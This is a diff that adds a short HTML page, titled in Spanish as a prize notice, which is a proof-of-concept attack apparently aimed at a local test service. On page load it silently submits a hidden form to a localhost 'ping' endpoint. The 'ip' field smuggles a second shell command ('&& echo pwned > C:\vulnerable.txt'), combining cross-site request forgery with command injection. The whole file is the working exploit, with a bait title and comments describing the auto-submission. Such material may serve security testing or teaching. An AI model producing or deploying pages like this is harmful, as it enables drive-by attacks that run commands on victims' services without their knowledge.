@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>¡Ganaste un premio!</title>
+</head>
+<body>
+<h1>Cargando tu premio...</h1>
+
+<form id="csrfForm" action="http://localhost:8080/ping" method="POST" style="display:none;">
+    <input type="hidden" name="ip" value="8.8.8.8 && echo pwned > C:\vulnerable.txt" />
+</form>
+
+<script>
+    // En cuanto el usuario entra a la página, el formulario se envía solo
+    document.getElementById('csrfForm').submit();
+</script>
+</body>
+</html>
